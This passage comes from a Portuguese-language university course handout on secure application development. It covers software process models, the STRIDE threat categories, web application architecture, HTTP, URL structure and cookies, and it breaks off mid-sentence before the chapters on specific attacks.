@@ -1,0 +1,1895 @@
+   >> Gestão da Segurança da Informação e Comunicações >> 2009-2011
+
+
+
+
+                                                                      VERSÃO 1
+
+
+SEGURANÇA NO DESENVOLVIMENTO
+                DE APLICAÇÕES                                          GSIC701
+
+
+
+
+                                 Maristela Terto de Holanda
+                           Jorge Henrique Cabral Fernandes
+                                                     Dilma Rousseff
+                                                 Presidente da República
+                             José Elito Carvalho Siqueira      Fernando Haddad
+          Ministro do Gabinete de Segurança Institucional      Ministro da Educação
+                                  Antonio Sergio Geromel       UNIVERSIDADE DE BRASÍLIA
+                                      Secretário Executivo     José Geraldo de Sousa Junior
+                            Raphael Mandarino Junior           Reitor
+ Diretor do Departamento de Segurança da Informação e          João Batista de Sousa
+                                       Comunicações            Vice-Reitor
+                                  Reinaldo Silva Simião        Pedro Murrieta Santos Neto
+           Coordenador Geral de Gestão da Segurança da         Decanato de Administração
+                           Informação e Comunicações
+                                                               Rachel Nunes da Cunha
+                                                               Decanato de Assuntos Comunitários
+                                                               Márcia Abrahão Moura
+                                                               Decanato de Ensino de Graduação
+                                                               Oviromar Flores
+                                                               Decanato de Extensão
+                                                               Denise Bomtempo Birche de Carvalho
+                                                               Decanato de Pesquisa e Pós-graduação
+                                                               Noraí Romeu Rocco
+                                                               Instituto de Ciências Exatas
+                                                               Priscila Barreto
+                                                               Departamento de Ciência da Computação
+
+                                                       CEGSIC
+                                                    Coordenação
+                                           Jorge Henrique Cabral Fernandes
+
+                                    Secretaria Pedagógica      Equipe de Produção Multimídia
+                                             Andréia Lacê      Alex Harlen
+                                      Eduardo Loureiro Jr.     Lizane Leite
+                                               Lívia Souza     Rodrigo Moraes
+                                        Odacyr Luiz Timm
+                                                               Equipe de Tecnologia da Informação
+                                         Ricardo Sampaio
+                                                               Douglas Ferlini
+                                        Assessoria Técnica     Osvaldo Corrêa
+                                           Gabriel Velasco
+                                                               Edição, Revisão Técnica e de Língua Portuguesa
+                                Secretaria Administrativa      Jorge Henrique Cabral Fernandes
+                            Indiara Luna Ferreira Furtado
+                                          Jucilene Gomes
+                                           Martha Araújo
+
+Texto e ilustrações: Maristela T. de Holanda; Jorge Henrique C. Fernandes | Capa, projeto gráfico e diagramação: Alex Harlen
+
+Desenvolvido em atendimento ao plano de trabalho do Programa de Formação de Especialistas para a Elaboração da
+         Metodologia Brasileira de Gestão de Segurança da Informação e Comunicações – CEGSIC 2009-2011.
+                                                                  Este material é distribuído sob a licença creative commons
+                                                                  http://creativecommons.org/licenses/by-nc-nd/3.0/br/
+                               >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+Sumário
+[5] Currículo resumido dos autores
+
+[6] 1. Introdução
+
+[7] 2. Software e seu Processo de Desenvolvimento
+        2.1 Software • . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  7
+        2.2 Processo de desenvolvimento de software •. . . . . . . . . . . . . . . . . . . . . . . . . . 8
+        2.3 Modelos de processo de software •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  8
+        2.4 O Problema da Segurança no Software •. . . . . . . . . . . . . . . . . . . . . . . . . . . . .  10
+
+[12] 3. Arquitetura de Aplicações Internet/Web
+        3.1 O Protocolo HTTP •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  13
+
+[16] 4. Riscos nos desenvolvimento de aplicações
+     Internet/Web
+        4.1 Injeção de SQL •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  18
+        4.2 Cross-Site Scripting (XSS) •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  19
+        4.3 Outros riscos de ataques •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  21
+
+[22] 5. Segurança no Desenvolvimento de Aplicações e
+     Software Seguro
+        5.1 Software Seguro •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  22
+        5.2 Desenvolvimento de Software Seguro •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  22
+        5.2.1 – SDL •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  23
+        5.2.1.1 Treinamento de Segurança •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  24
+        5.2.1.2 Requisitos •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  25
+        5.2.1.3 Design •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  25
+        5.2.1.4 Implementação (Codificação Segura) • . . . . . . . . . . . . . . . . . . . . . . . . . . .  25
+        5.2.1.5 Verificação •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  25
+        5.2.1.6 Release (liberação de versões) • . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  25
+        5.2.1.7 Resposta •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  26
+        5.2.2 – CLASP • . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  26
+        5.2.2.1 Visões CLASP •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  26
+        5.2.2.2 Recursos CLASP •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  27
+        5.2.2.3 Caso de uso de Vulnerabilidades •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  28
+        5.3 Codificação Segura e Programação Defensiva •. . . . . . . . . . . . . . . . . . . . . . .  30
+
+
+                                                                                                                                                   3
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+        5.3.1 Codificação segura no CERT •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  32
+        5.3.2 Codificação segura no OWASP •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  32
+        5.3.3 Codificação segura na Microsoft •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  34
+        5.4 A segurança de aplicações na gestão da segurança da informação • . .  34
+
+[35] 6. Segurança dos Arquivos do Sistema
+        6.1 Proteção dos dados para teste de sistema • . . . . . . . . . . . . . . . . . . . . . . . . . .  35
+        6.2 Controle de acesso ao código-fonte de programa •. . . . . . . . . . . . . . . . . . .  36
+
+[37] 7. Gestão de Vulnerabilidades Técnicas
+        7.1 Procedimentos para a Gestão de Vulnerabilidade •. . . . . . . . . . . . . . . . . . .  38
+        7.2 Processo de Gerenciamento de Atualizações da Microsoft •. . . . . . . . . . .  38
+        7.3 Gerenciamento de Patch Ecora •. . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . . .  40
+
+[41] 8 Conclusões
+
+[42] Referências Bibliográficas
+
+
+
+
+                                                                                                                            4
+                          >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+CURRÍCULO RESUMIDO DA AUTORA
+
+Maristela Terto de Holanda
+mholanda@cic.unb.br
+
+      Possui graduação em Engenharia Elétrica pela Universidade Federal do Rio Grande do
+Norte (1996), mestrado na área de Certificação Digital pelo departamento de Engenharia Elé-
+trica pela Universidade de Brasília (1999) e doutorado em Banco de Dados pelo departamento
+de Engenharia Elétrica pela Universidade Federal do Rio Grande do Norte (2007). Professora
+Adjunta da Universidade de Brasília desde 2009. Pesquisadora da área de banco de dados com
+ênfase em controle de concorrência, sistemas distribuídos e móveis, banco de dados geográfi-
+cos banco de dados para bioinformática. Também atual na área de desenvolvimento web com
+estudos relacionados com acessibilidade e segurança.
+
+
+
+
+CURRÍCULO RESUMIDO DO AUTOR
+
+Jorge Henrique Cabral Fernandes
+jhcf@unb.br
+
+     Jorge Henrique Cabral Fernandes é professor do Departamento de Ciência da Compu-
+tação do Instituto de Ciências Exatas e da Pós-Graduação em Ciência da Informação da Fa-
+culdade de Ciência da Informação, ambas da Universidade de Brasília. Foi coordenador dos
+Cursos de Especialização em Gestão da Segurança da Informação e Comunicações – CEGSIC
+2007-2008, CEGSIC 2008-2009 e é coordenador do CEGSIC 2009-2011. Possui títulos de Doutor
+(2000) e Mestre (1992) em Ciência da Computação pelo Centro de Informática da Universida-
+de Federal de Pernambuco. É Especialista em Engenharia de Sistemas pelo Departamento de
+Informática e Matemática Aplicada da Universidade Federal do Rio Grande do Norte (1988) e
+Bacharel em Ciências Biológicas pelo Centro de Biociências da Universidade Federal do Rio
+Grande do Norte (1987). Servidor público de universidades federais desde 1984, atualmente se
+dedica à pesquisa, ensino e extensão nas áreas de informação e computação, com ênfase em
+fundamentos, gestão, governança da segurança e software.
+
+
+
+
+                                                                                               5
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+1. Introdução
+   Esse texto é um guia de referência para estudos da Disciplina Segurança no Desenvolvi-
+mento de Aplicações, do Curso de Especialização em Gestão da Segurança da Informação e
+Comunicações 2009-2011, CEGSIC 2009-2011.
+     Ao final do texto espera-se que o leitor seja capaz de perceber as características e desafios
+gerais que se aplicam ao desenvolvimento de aplicações de software para o ambiente Internet/
+Web, bem como algumas práticas recomendadas na Seção 12 da norma ISO/IEC 17799:2005, que
+aborda Segurança na Aquisição, desenvolvimento e manutenção de sistemas de informação. Os
+principais conceitos abordados no texto são: Software e seu processo de desenvolvimento (se-
+ção 2); Arquitetura de Aplicações Internet/Web (seção 3); principais riscos de ataques aos quais
+estão sujeitas aplicações na internet/Web (seção 4); processos e métodos para segurança no de-
+senvolvimento de software (seção 5); recomendações para segurança de arquivos em sistemas
+computacionais (seção 6) e gestão de vulnerabilidades técnicas (seção 7).
+
+
+
+
+                                                                                                     6
+                              >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+2. Software e seu Processo de
+Desenvolvimento
+    Um software é desenvolvido em um processo de desenvolvimento, que é usualmente
+construído baseado em um modelo de processo previamente descrito na comunidade de en-
+genharia de software1, a partir das experiências de sucessos e insucessos das organizações
+produtoras de software.
+
+
+
+2.1 Software
+    Existem na literatura algumas definições em relação à palavra software, dentre as quais
+destacam-se as apresentadas a seguir.
+                             “Software de computador é o produto que os profissionais de software
+                             constroem e, depois, mantém ao longo do tempo. Abrange programas
+                             que executam em computadores de qualquer tamanho e arquitetura,
+                             conteúdo que é apresentado ao programa a ser executado e docu-
+                             mentos tanto em forma impressa quanto virtual que combinam todas
+                             as formas de mídia eletrônica” (PRESSMAN, 2006).
+                             “Software é um conjunto de programas de computador e a documen-
+                             tação associada. Software não é apenas o programa mas também
+                             toda a documentação associada e os dados de configuração necessá-
+                             rios para fazer com que esses programas operem corretamente” (SOM-
+                             MERVILLE, 2005).
+     Um software pode ser composto por apenas algumas poucas dezenas de linhas de código
+construídas por um programador em poucas horas, bem como pode ser composto por mi-
+lhões de linhas de código, imagens, dados de configuração, documentação etc, resultantes de
+um laborioso processo envolvendo centenas de pessoas que trabalham de forma coordenada
+durante vários anos. Existe, portanto, uma variedade de tipos de software, mas conforme Stair
+e Reynolds (2006), os software2 podem ser classificados em dois tipos principais: software de
+sistema, que são os que controlam as operações básicas de um computador (sistema opera-
+cional, dentre outros) e software de aplicação para fins específicos, como, por exemplo, o que
+realiza o controle financeiro de uma empresa específica. O software de aplicação pode ser cha-
+mado simplesmente de aplicação ou aplicativo e é o foco desse texto.
+     Conforme destaca Fernandes (2010a), um software de aplicação, em geral, é parte de um
+sistema automatizado, e serve para automatizar um processo organizacional. Um software de
+sistema, por outro lado, automatiza um processo computacional que usualmente não teria
+viabilidade de ser executado por um ser humano, por exemplo, o processamento de pacotes
+do IP (Internet Protocol) em um dispositivo de redes de computadores.
+    Um software deve sempre satisfazer as necessidades dos seus clientes3 e usuários4. O sof-
+tware também deve ter um desempenho sem falhas por um longo período de tempo e deve
+
+
+      1   Engenharia de software pode ser definida como a disciplina que visa a construção multipessoal
+          de software multiversional (IEEE Computer Soceity, 2004). Em outras palavras, muitas pessoas
+          desenvolvendo um produto de software durante um período de tempo no qual são lançadas
+          diversas versões do software (meses, dias, anos e décadas). Para uma visão geral da engenharia
+          de software recomendam-se os livros de Sommerville (2005), Pressman (2006). Na página http://
+          www.cic.unb.br/~jhcf também é possível ter acesso a apresentações introdutórias do assunto.
+      2   O plural de software é software mesmo, isso é, sem s ao final da palavra.
+      3   Os clientes de um software são as pessoas responsáveis pela aquisição e implantação do software,
+          usualmente representam uma organização que precisa automatizar um sistema de informações.
+      4   Os usuários de um software são os que entram em contato direto com o aplicativo de software,
+          e que usam ativamente a interface do sistema de informações automatizado pelo software.
+
+
+                                                                                                             7
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+ser de fácil modificação (PRESSMAN, 2006). Nesse contexto, Sommerville (2005) destaca os
+seguintes atributos essenciais de qualidade de um software:
+     •   Facilidade de manutenção: o software deve ser escrito de modo que possa evoluir
+         para atender às necessidades mutáveis dos clientes e usuários.
+    •    Nível de confiança compatível com o uso: o nível de confiança envolve confiabilidade,
+         proteção e segurança.
+    •    Eficiência: o software não deve desperdiçar os recursos do sistema computacional no
+         qual é executado.
+    •    Facilidade de uso: o software deve ser de fácil utilização, deve ter uma interface apro-
+         priada e documentação adequada.
+
+     Para que tais atributos de qualidade sejam alcançados se faz necessário que o software
+seja desenvolvido por meio de um processo adequado.
+
+
+
+2.2 Processo de desenvolvimento de software
+    Um processo de software é um conjunto de atividades e resultados associados, desenvol-
+vidos ciclicamente (como qualquer processo) em uma organização produtora de software, e
+que busca gerar um software com qualidade ou atributos esperados. Segundo Sommerville
+(2005), são atividades fundamentais comuns a todos os processos de software:
+    •     Especificação do software: as funcionalidades do software e as restrições em sua ope-
+          ração devem ser previamente definidas em alguma fase do processo.
+    •    Desenvolvimento do software. O processo deve fazer com que o software a ser produ-
+         zido atenda às suas especificações.
+    •    Validação de software. O processo deve validar o software, para garantir que ele faça
+         o que o cliente deseja.
+    •    Evolução do software. O processo deve permitir que software, durante sua evolução
+         ao longo de várias versões, continue a atender à periódica mudança de necessidades
+         de seus clientes e usuários.
+
+     Toda organização adota um processo de desenvolvimento de software, mesmo que ele
+seja caótico. A melhoria de processos de produção de software depende, muitas vezes, de en-
+volvimento de consultores em melhoria de processo.
+
+
+
+2.3 Modelos de processo de software
+     O processo de software executado em uma organização é usualmente formulado com base
+em uma coleção de padrões previamente descritos, e que definem um conjunto de atividades,
+ações, tarefas de trabalho, produtos de trabalho e/ou comportamento relacionados necessários
+ao desenvolvimento de software em geral. Dessa forma, um modelo de processo de software
+agrega um conjunto distinto de atividades, ações e tarefas, marcos e produtos de trabalho que
+são necessários para fazer engenharia de software com qualidade (PRESSMAN, 2006).
+     Segundo Pressman (2006), [um modelo de] processo de software pode ser visto como um
+roteiro que deve ser seguido para criar um software de alta qualidade em um tempo deter-
+minado. Tal modelo de processo é, portanto, uma representação abstrata de um processo de
+software (SOMMERVILLE, 2005), e precisa ser ajustado às necessidades específicas e concretas
+do processo de software de cada organização em particular, bem como às características es-
+pecíficas do software que deve ser desenvolvido, usualmente no contexto de um projeto, com
+prazo e custos limitados.
+    Vários modelos de processo de software foram descritos ao longo dos cerca de 40 anos
+de evolução da engenharia de software, e a seguir são apresentados os modelos Cascata e do
+Processo Unificado.
+
+
+
+                                                                                                    8
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+     O Modelo em cascata, algumas vezes chamado de modelo de ciclo de vida clássico, su-
+gere uma abordagem sequencial para o desenvolvimento de software. Esse modelo é o mais
+antigo da engenharia de software (PRESSMAN, 2006). Outros modelos de processo de software
+podem ser encontrados na literatura, tais como modelo incremental, evolucionário, espiral.
+     Um modelo de processo muito utilizado atualmente, é o [modelo de] Processo Unifica-
+do, criado por Ivar Jacobson, Grady Booch e James Rumbaugh que traz a necessidade de um
+processo de software guiado por caso de uso, centrado na arquitetura, iterativo e incremental
+(Pressman, 2006; Sommerville, 2005).
+     O [modelo de] Processo Unificado, representado na Figura 1, organiza em duas dimensões
+as várias atividades, ações, tarefas de trabalho, produtos de trabalho e comportamento relacio-
+nados necessários ao desenvolvimento de software:
+     •    O eixo horizontal do Processo Unificado representa o tempo e mostra as várias fases
+          do processo de desenvolvimento, cada uma com suas metas específicas. As quatro
+          fases do [modelo de] Processo Unificado possuem metas específicas e que incluem
+          (SCOTT, 2003):
+         ––   na Iniciação, também chamada de Concepção, a meta é estabelecer a viabilidade
+              do sistema de software proposto;
+         ––   na Elaboração a meta é estabelecer a capacidade para a construção do novo sis-
+              tema de software, dadas as características arquiteturais do software, as restrições
+              financeiras e de cronograma do projeto, entre outros;
+         ––   na Construção á meta é a construção plena do sistema de software, de forma ite-
+              rativa (em vários ciclos de trabalho) e incremental (os requisitos do software são
+              gradual e cumulativamente implementados em cada iteração); e
+         ––   na Transição a meta é entregar o sistema completamente funcional ao ambiente
+              operacional do cliente.
+    •    O eixo vertical do Processo Unificado apresenta as principais disciplinas do processo
+         de desenvolvimento de software, nas quais atuam os profissionais que desempenham
+         papéis especializados:
+         ––   Modelagem de negócios
+         ––   Requisitos (ou necessidades dos clientes e usuários).
+         ––   Análise e Design (do software)
+         ––   Implementação (construção de código e componentes)
+         ––   Teste (inclusive Validação)
+         ––   Implantação (do software em seu ambiente operacional)
+         ––   Gerenciamento de configuração e mudanças
+         ––   Gerenciamento de projeto
+         ––   Ambiente (de desenvolvimento de software)
+
+
+
+
+                                                                                                    9
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+                        Figura 1 – Processo Unificado. Fonte: (SCOTT, 2003).
+
+
+     Na Figura 1 destaca-se que ao longo das fases do Processo Unificado varia o esforço dos
+profissionais que atuam em cada uma das disciplinas. Por exemplo, na fase de Iniciação maior
+esforço é despendido pelos que atuam na modelagem de negócios e Requisitos. Na fase de
+Elaboração diminui o esforço da Modelagem de Negócios e de Requisitos e aumenta o esforço
+de Análise e Design.
+
+
+                           O Processo Unificado é às vezes chamado de RUP (Rational Unified
+                           Proccess) por causa da Rational Corporation empresa pioneira no
+                           desenvolvimento de ferramentas e tecnologias para apoiar o de-
+                           senvolvimento do software (Pressman, 2006). A Rational foi incor-
+                           porada à IBM Corporation no início deste século.
+
+
+
+2.4 O Problema da Segurança no Software
+     Software é um componente fundamental5 na automação dos processos de sistemas de
+informação e processos da infra-estrutura computacional. Se esses processos de sistemas de
+informação e de infraestrutura computacional falham, seja por causas acidentais, como erros
+de um operador humano ou erros na programação do software, seja por causas intencionais,
+como ataques por um hacker, vários são os problemas que podem ser gerados. De fato, pode-
+-se dizer que, de forma complementar aos incidentes de segurança decorrentes de falhas ou
+ataques do componente humano no trato da informação, a grande maioria dos demais inci-
+dentes de segurança da informação tem sua origem nas vulnerabilidades presentes no softwa-
+re. Um dos principais fatores causadores dessas vulnerabilidades é a codificação ingênua do
+software por um programador, quando o mesmo considera basicamente os cenários positivos
+de execução de um código, sem se preocupar com o caso de usuários maliciosos.
+
+
+
+      5   É também fundamental para o desenvolvimento tecnológico, social e econômico.
+
+
+                                                                                               10
+                            >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+     Os incidentes decorrentes da exploração dessas vulnerabilidades são geralmente relacio-
+nados com a indisponibilidade, a divulgação indevida de informação e a perda de integridade
+da informação.
+     A Microsoft (2010) usa o acrônimo STRIDE para classificar os efeitos que podem ser provo-
+cados em decorrência de falhas de segurança em uma aplicação, sendo: S de spoofing (falsifica-
+ção de identidade de um usuário); T de tampering (adulteração de integridade da informação
+ou do sistema); R de repudiation (repudiação ou negação de execução de ato previamente
+cometido por um usuário); I de Information disclosure (divulgação indevida de informação);
+D de denial of service (negação de serviço); e E de elevation of privilege (escalação de privilé-
+gios indevidos por parte de um usuário). Esses efeitos podem produzir impactos de baixo a
+alto valor, dependendo do tipo de aplicação ou sistema computacional no qual o software
+está executando. Podem gerar incidentes simples envolvendo, por exemplo, a necessidade de
+reinstalar um aplicativo em uma máquina de uso pessoal, bem como incidentes que impactam
+vidas humanas, como a perda de controle de um sistema de geração ou transmissão de ener-
+gia elétrica, ou de sistemas de comunicação, de defesa, de transportes, médico-hospitalares
+etc. O livro de Neumann (1995) apresenta uma grande compilação de incidentes de segurança
+computacional ocorridos até o ano de 19956.
+     Considerado o cenário acima descrito, torna-se claro que a segurança da informação em
+ambientes tecnológicos depende em grande parte da adoção de segurança para a aquisição e
+desenvolvimento de software. Ocorre que os modelos de processo de software desenvolvidos
+até antes da disseminação da Internet, como Cascata e UP, foram concebidos em um momento
+histórico e tecnológico onde ainda não havia preocupação generalizada com os vários proble-
+mas de segurança decorrentes da exposição das aplicações computacionais às redes abertas.
+Conforme destaca Fernandes (2010a), a exposição de uma aplicação à Internet aumenta enor-
+memente a possibilidades de ataques e exploração de vulnerabilidades nessa aplicação. Em
+resposta a essa situação recente, o desenvolvimento de software tem evoluído nos últimos seis
+anos visando incorporar de forma mais explícita o trato de questões de segurança da informa-
+ção durante seu desenvolvimento. Antes de apresentar quais são estas evoluções, a próxima
+seção apresenta uma breve introdução às características arquiteturais de aplicações computa-
+cionais para o ambiente Internet/Web, visando dar ao leitor uma noção mais precisa dos riscos
+aos quais estão sujeitos tais tipos de aplicações. Embora a abordagem seja parcial, visto que
+nem todas as aplicações são para ambiente Web e Internet, espera-se que a exposição permita
+a compreensão da amplitude do problema de segurança no desenvolvimento de aplicações.
+
+
+
+
+      6    Muitos mais incidentes e acidentes atribuídos a falhas em computadores ocorreram depois da
+          publicação do livro de Neumann, e informação mais atualizada pode ser encontrada em http://
+          catless.ncl.ac.uk/Risks/.
+
+
+                                                                                                        11
+                             >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+3. Arquitetura de Aplicações Internet/Web
+
+
+
+
+          Figura 2 – Uma Arquitetura Abstrata para Aplicações Internet/Web. Fonte: Os autores.
+
+
+
+    Na Figura 2 são ilustrados componentes computacionais que estão relacionados com a
+arquitetura de um software aplicativo (aplicação) na Web, que é um tipo de aplicação baseada
+no modelo cliente-servidor. Estes componentes são:
+    •    Cliente. O cliente é usualmente um computador que executa um navegador Web (bro-
+         wser7), que manipula textos e programas escritos nas linguagens HTML8 (HyperText
+         Markup Language), javascript9 e XML10 (eXtensible Markup Language), dentre outros
+         elementos. O computador cliente se comunica com o servidor enviado solicitações,
+         pedidos ou “requests” baseados no protocolo de comunicação chamado de HTTP
+         (HyperText Transfer Protocol11). Uma aplicação web usualmente é composta por uma
+         quantidade variável de clientes, que pode variar de umas poucas unidades até mi-
+         lhões de computadores, celulares etc;
+
+
+
+      7   Veja uma definição mais aprofundada do que é um navegador web em http://en.wikipedia.org/
+          wiki/Web_browser. A página em português não contém informação precisa sobre o que é um
+          browser.
+      8   Para uma introdução à linguagem de construção de páginas HTML veja http://pt-br.html.net/
+          tutorials/html/
+      9   Para uma introdução à linguagem de programação Javascript veja http://www.javascript-tuto-
+          rial.com.br/content-cat-1.html
+      10 Para uma introdução à linguagem de marcação de dados XML, em língua inglesa, veja http://
+         www.w3schools.com/xml/default.asp.
+      11 A especificação detalhada e didática do protocolo http é descrita, em língua inglesa, em http://
+         www.w3.org/Protocols/rfc2616/rfc2616.html.
+
+
+                                                                                                            12
+                             >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+    •     Servidor. O computador servidor possui componentes de software que são capazes
+          de entender as solicitações HTTP enviadas pelo cliente, além de conter componen-
+          tes relacionados com a própria aplicação que deve automatizar algum sistema de
+          informações. As aplicações web são escritas em diferentes linguagens de programa-
+          ção, por exemplo, Java, PhP, C#.NET, Perl, ASP, JSP, JSF, dentre outras. Uma aplicação
+          web usualmente contém uma quantidade de servidores, que variam de um a algumas
+          dezenas de servidores, dependendo do porte da aplicação. Os servidores atuam de
+          forma coordenada e muitas vezes são replicados, por questões de tolerância a falhas
+          e melhoria de desempenho.
+    •     Sistema Gerenciador de Banco de Dados: Um ou mais bancos de dados usados por
+          uma aplicação Web residem usualmente em computadores distintos do servidor web,
+          chamados SGBDs. Os SGBDs são acessados diretamente apenas pelos servidores Web,
+          por meio de comandos da linguagem SQL12 (Structured Query Language). Nos bancos
+          de dados estão armazenados os dados e informações utilizadas pela aplicação. Uma
+          aplicação web usualmente acessa vários bancos de dados, muitas vezes replicados
+          por questões de tolerância a falhas e melhoria de desempenho.
+    •     Internet/Web. A Internet é a rede mundial que permite a conectividade entre os mi-
+          lhões de computadores servidores e os bilhões de computadores clientes. Os compu-
+          tadores servidor e cliente que conversam por meio do protocolo HTTP e sua variante
+          de transmissão de dados criptografados, o protocolo HTTPS, constituem o que se
+          chama de World Wide Web (WWW) ou simplesmente Web. A existência da Internet/
+          Web, interposta entre os servidores e clientes é a fonte de sucesso das aplicações web,
+          mas também é a principal origem dos ataques contra a segurança de tais aplicações.
+
+
+    Um elemento central para o sucesso no funcionamento das aplicações web é o protocolo
+HTTP, que é implementado tanto pelos servidores web como pelos browsers (navegadores), e
+descrito a seguir.
+
+
+
+3.1 O Protocolo HTTP
+     O HTTP (Hypertext Transfer Protocol) é um protocolo para sistemas de informações distribuídos
+e hipermídia. Através desse protocolo é possível a um cliente navegar na web, enviado solicitações
+http e recebendo respostas http de vários servidores web, de forma simultânea ou concorrente.
+     O protocolo HTTP foi projetado para permitir a transferência de documentos HTML e ou-
+tros recursos hipermídia como imagens, scripts, arquivos de som etc, especialmente do servi-
+dor web para o cliente web, mas também na direção do cliente web para o servidor web. No
+protocolo HTTP um cliente, que é usualmente um browser (navegador), que reside em um
+computador cliente, e que faz uma solicitação ou pedido (Request) a um aplicativo que reside
+no servidor, seja de forma explícita, por meio da digitação de uma URL no browser ou de forma
+implícita, por meio de navegação em hiperlinks. O servidor web é um aplicativo que responsá-
+vel por produzir respostas (Response) em decorrência das solicitações do cliente (browser). A
+Figura 3 ilustra esse processo.
+
+
+
+
+        12 Para uma breve apresentação da linguagem SQL veja http://pt.wikipedia.org/wiki/SQL . Para
+           uma introdução completa à linguagem SQL, em inglês, veja http://www.w3schools.com/sql/
+           default.asp.
+
+
+                                                                                                       13
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+
+
+                   Figura 3: Comunicação via o Protocolo http. Fonte: Os Autores.
+
+
+
+     O endereço que é inserido pelo usuário de um navegador para acessar um recurso, em geral
+uma página, localizado em um determinado servidor na web é chamado de URL (Universal Re-
+source Locator). Uma URL é composta pela regra de formação descrita na Figura 4, que contem:
+         a.   Protocolo usado na comunicação, usualmente o HTTP;
+         b.   Endereço IP ou nome de domínio da máquina;
+         c.   A porta na qual o servidor web recebe o pedido de conexão;
+         d.   O caminho do programa e as variáveis que são passadas na solicitação.
+    A porta padrão das URLs que usam o protocolo HTTP é a de número 80. Quando o servi-
+dor web responder por essa porta não é necessário informar esse número na URL. Na Figura 4
+cada uma das partes é ilustrada.
+
+
+
+
+                    Figura 4: Regra de formação de uma URL. Fonte: Os Autores.
+
+
+
+                                                                                                14
+                           >> CEGSIC 2009-2011 >> Segurança no Desenvolvimento de Aplicações
+
+
+    A parte da url que vem após o sinal de interrogação é chamada de QUERY, e usualmente
+contém variáveis e seus respectivos valores, que foram encaminhados pelo cliente na solicita-
+ção HTTP. A Figura 5 apresenta um exemplo de uma QUERY que tem duas variáveis: nome e
+cargo, com os seus respectivos valores. As variáveis da QUERY são separadas pelo símbolo &.
+
+
+
+
+                        Figura 5: Um exemplo de QUERY. Fonte: Os Autores.
+
+
+
+     O texto abaixo apresenta um exemplo completo de uma URL fictícia, onde se supõe que
+seria usada para fazer consulta por meio do protocolo http, junto ao cadastro de usuários de
+um sítio web localizado no computador cujo nome de domínio é www.cic.unb.br. O caminho
+da aplicação é /cadastro/consulta e a query é nome=Maristela&cargo=Aluna.
+
+
+    http://www.cic.unb.br:80/cadastro/consulta?nome=Maristela&cargo=Aluna
+
+
+     O Protocolo http, descrito em detalhes na RFC 2618, é um protocolo originalmente con-
+cebido para facilitar a navegação de browsers através de uma rede de páginas HTML nas quais
+não há geração dinâmica de informação criada ao longo de uma sessão de trabalho. Sendo
+assim, foi projetado para uso em sistemas de informação stateless, isso é, em sistemas que
+não guardam o estado de sessões de trabalho ou de transações. Sessões de trabalho podem
+ser realizadas por meio do processamento de uma sequência de pedidos e respostas HTTP
+vinculados, como é comum ocorrer em sítios de comércio eletrônico. Ocorre que após o desen-
+volvimento do modelo hipermídia da Web os ambientes da Internet e da Web mostraram-se
+altamente propícios à construção de sistemas de informação transacionais, especialmente de
+comércio eletrônico. Nesse caso, se fez necessário criar extensões à arquitetura de aplicações
+web, as quais permitem a vinculação de vários pedidos e respostas HTTP a um único navega-
+dor web, visando facilitar a programação de sistemas transacionais. Essa extensão consistiu
+basicamente da criação de cookies HTTP e sessões web.
+     Um cookie HTTP é um minúsculo conjunto de informações que são repetidamente copia-
+das do servidor para o cliente web e do cliente web para o servidor, em cada um dos pedidos
+e respostas HTTP trocados entre dois agentes ao longo de várias horas e dias de interação. O
+cookie carrega usualmente, entre outras informações, um identificador único gerado aleato-
+riamente quando do processamento do primeiro pedido enviado pelo navegador ao servidor,
+que é o identificador da sessão web do navegador. A sessão web, identificada pelo número
+contido no cookie, consiste em um conjunto de dados armazenados no servidor web que guar-
+dam detalhes da vinculação da interação de um usuário com um determinado servidor web.
+Através da sessão web é possível criar aplicações que utilizam conceitos como carrinho de
